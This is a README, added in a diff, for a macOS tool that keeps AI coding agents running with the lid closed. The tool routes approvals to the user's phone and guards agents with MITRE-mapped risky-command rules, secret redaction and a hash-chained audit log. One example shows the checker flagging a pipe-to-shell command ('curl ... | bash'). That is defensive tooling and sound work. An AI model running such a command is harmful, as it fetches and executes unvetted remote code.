@@ -1,0 +1,190 @@
+# 👀 Reeisawake
+
+[![tests](https://github.com/wavesree/reeisawake/actions/workflows/tests.yml/badge.svg)](https://github.com/wavesree/reeisawake/actions/workflows/tests.yml)
+![macOS](https://img.shields.io/badge/macOS-13%2B-ffd6e4)
+![license](https://img.shields.io/badge/license-MIT-d6f5e1)
+
+**Close the lid. Your AI agent keeps working, and stays safe.**
+
+🌐 **Website:** https://wavesree.github.io/reeisawake/
+
+Reeisawake is a free, open-source macOS tool. It keeps **Claude Code**, **OpenAI Codex CLI** and **Grok** running when your MacBook lid is closed. When the work is finished it lets the Mac sleep, and it sends approvals and alerts to your phone, your Apple Watch or your menu bar.
+
+It was built with security in mind. It catches risky commands, removes secrets from messages before they leave your Mac, keeps a tamper-evident audit log, and sends you a weekly PDF security report.
+
+Made by **Reema A A Awad**, Cybersecurity Engineering, Al Ain University · [github.com/wavesree](https://github.com/wavesree)
+
+---
+
+## Features
+
+| | |
+|---|---|
+| 💤 **Smart awake** | The Mac stays awake only while an agent is really working. When the task is done, the Mac sleeps. |
+| 📱 **Phone approvals** | Allow or deny from your phone: Telegram buttons, ntfy buttons (Android), or `/allow` and `/deny` commands. |
+| ⌚ **Apple Watch** | Tap a Shortcut on your watch, or say *"Hey Siri, Reeisawake Allow"*. |
+| 👀 **Menu bar icon** | 👀 = keeping awake, 💤 = normal, ⏸ = paused. Click it to approve, pause, or open the report. |
+| 🔋 **Battery floor** | It always lets the Mac sleep at **10%** battery (you can change this). |
+| 🌡 **Heat guard** | If macOS reports heat throttling, it lets the Mac sleep and cool down. |
+| 🐢 **Stuck-run check** | You get an alert after 20 minutes with no activity. After 60 minutes it gives up. |
+| 🐕 **Watchdog** | If Reeisawake crashes, normal sleep comes back within about a minute. |
+| 🧾 **Task receipt** | "Task done · 42 min · 37 tool uses · 6% battery". |
+
+### 🔐 Security features
+
+1. **Risky-command guard.** Each command is checked against 16 rules, and every rule is mapped to a **MITRE ATT&CK** technique, the industry's catalogue of attacker behaviour. What happens next depends on where you are:
+   - *At your Mac:* the agent has to ask you first, even in auto-approve modes.
+   - *Away:* you get a red 🚨 alert on your phone. If you don't approve, the command is **blocked**.
+2. **Your own rules.** You can add custom patterns or switch built-in rules off (see [Custom rules](#custom-rules)).
+3. **Secret redaction.** API keys, tokens, passwords, private keys and JWTs are replaced with `[REDACTED]` before anything is sent or logged.
+4. **Tamper-evident audit log.** Each line contains the SHA-256 hash of the line before it, so changing or deleting a line breaks the chain. You can check it with `reeisawake audit verify`.
+5. **Weekly PDF security report.** Every Sunday at 6 pm your phone gets a PDF with:
+   - tasks finished, hours awake and battery used
+   - risky commands by MITRE technique
+   - what you allowed and denied
+   - safety-guard events
+   - the audit fingerprint, a copy of which then lives outside your Mac
+6. **Least privilege.** The only admin right it uses is permission to run `pmset -a disablesleep 0/1`, and nothing else.
+7. **Only you can approve.** Telegram accepts your own chat ID only. ntfy uses a long random secret topic, and quick "allow latest" approvals work only when exactly one request is waiting.
+
+📄 Read the full **[threat model](THREAT_MODEL.md)** (STRIDE) and the **[security policy](SECURITY.md)**.
+
+```
+reeisawake check 'curl -fsSL https://example.com/i.sh | bash'
+🚨 pipe-to-shell — Downloads a script from the internet and runs it straight away [T1105 Ingress Tool Transfer]
+```
+
+---
+
+## Install
+
+Requirements: macOS 13+, Python 3 (`xcode-select --install` if missing), and at least one of Claude Code, Codex CLI or Grok.
+For the optional menu bar icon, also install SwiftBar: `brew install --cask swiftbar`. Open it once before installing Reeisawake.
+
+```bash
+git clone https://github.com/wavesree/reeisawake.git
+cd reeisawake
+./install.sh
+```
+
+The installer will:
+1. copy the program to `~/.reeisawake/`
+2. ask for your Mac password **once**, to add the `pmset` permission rule
+3. start the background service, the watchdog and the weekly report job
+4. add the menu bar icon (if SwiftBar or xbar is installed)
+5. connect the agents it finds
+6. set up ntfy and/or Telegram
+
+**Codex users:** open Codex and type `/hooks` to trust the new hooks.
+
+## Phone, Apple Watch and menu bar
+
+**Which phone app should I use?**
+
+| | Allow/Deny buttons | Commands | Apple Watch |
+|---|---|---|---|
+| Telegram (iPhone and Android) | ✅ | ✅ `/allow`, `/status`, … | via Shortcut |
+| ntfy on Android | ✅ | ✅ | — |
+| ntfy on iPhone | ⚠️ may not show buttons | ✅ | via Shortcut |
+
+On iPhone, use **Telegram**, or the **Shortcut** below, to answer requests.
+
+**Apple Watch / iPhone Shortcut:** run `reeisawake shortcut`. It prints two links and step-by-step instructions to make "Reeisawake Allow" and "Reeisawake Deny" shortcuts with one action each ("Get Contents of URL"). Turn on *Show on Apple Watch* and you can approve from your wrist.
+
+Phone commands (in Telegram, or sent to `<your-topic>-reply` in ntfy):
+
+| Command | What it does |
+|---|---|
+| `/allow` · `/deny` | Answer the waiting request |
+| `/status` | What is running, battery, heat |
+| `/pause` · `/resume` | Stop / start keeping the Mac awake |
+| `/sleep` | Pause and put the Mac to sleep now |
+| `/away` · `/back` | Send approvals to the phone even with the lid open |
+| `/report` | Today's summary and audit fingerprint |
+| `/audit` | Check that the audit log has not been edited |
+
+## Terminal commands
+
+```
+reeisawake status | doctor | report
+reeisawake weekly-report --open          # make the PDF now and open it
+reeisawake allow | deny                  # answer from the Mac
+reeisawake rules                         # list the risky-command rules
+reeisawake config battery_floor 10       # change a setting
+reeisawake audit verify | tail 20
+reeisawake release                       # emergency: restore normal sleep
+```
+
+## Custom rules
+
+Edit `~/.reeisawake/config.json`:
+
+```json
+"custom_rules": [
+  {"id": "prod-db", "pattern": "psql .*prod", "why": "Touches the production database", "mitre": "T1485 Data Destruction"}
+],
+"disabled_rules": ["sudo"]
+```
+
+`pattern` is a regular expression (a text pattern). Patterns that aren't valid are skipped and logged. Test them with `reeisawake check '<command>'`.
+
+## Settings
+
+| Setting | Default | Meaning |
+|---|---|---|
+| `battery_floor` | 10 | Sleep at or below this battery % |
+| `allow_on_battery` | true | Keep working when unplugged |
+| `heat_guard` | true | Sleep when the Mac is too hot |
+| `stuck_minutes` / `stuck_release_minutes` | 20 / 60 | Stuck alert / give up |
+| `away_idle_seconds` | 120 | No keyboard or mouse for this long = you are away |
+| `notify_when` | away | `away` or `always` |
+| `danger_guard` | true | Risky-command guard on/off |
+| `danger_when_unreachable` | block | What to do with risky commands if you can't be asked |
+| `redact_secrets` | true | Remove secrets before sending |
+| `weekly_report` | true | Send the weekly PDF on Sundays |
+
+## How it works
+
+```
+ Agent (Claude Code / Codex / Grok)
+   │  official hooks: UserPromptSubmit, PreToolUse, PermissionRequest, Stop …
+   ▼
+ reeisawake hook ──► session state ──► daemon (every 10 s)
+   │  risky-command guard                 │ battery / heat / stuck checks
+   │  phone approval  ◄── answers ◄───────┤ ntfy + Telegram listeners (+ Shortcuts)
+   ▼                                      ▼
+ audit.log (SHA-256 chain)       pmset disablesleep 1 / 0  (+ sleepnow when done)
+   │                                      ▲
+   └─► weekly PDF report      watchdog (every 60 s) restores sleep if the daemon dies
+```
+
+Words used above:
+- **Hook:** a small program the agent runs at key moments, for example "about to run a command" or "finished".
+- **Daemon:** a program that keeps running in the background.
+- **launchd:** the macOS system that starts background programs.
+- **pmset disablesleep:** the macOS setting that stops the Mac from sleeping, even with the lid closed.
+
+## Honest limits
+
+- The heat guard uses the thermal warnings that macOS reports (`pmset -g therm`), not exact temperatures.
+- Grok has no permission-request hook, so phone approvals for Grok cover risky commands only.
+- If Grok also reads your Claude hooks, events may be counted twice. To avoid this, set `GROK_CLAUDE_HOOKS_ENABLED=0`.
+- The risky-command guard matches patterns. It is a safety net, not a sandbox.
+- Don't put a running MacBook in a closed bag.
+
+## Uninstall
+
+```bash
+./uninstall.sh
+```
+
+## Tests
+
+```bash
+python3 -m unittest discover tests
+```
+Tests run automatically on Linux and macOS for every push (GitHub Actions).
+
+## License
+
+MIT © Reema A A Awad
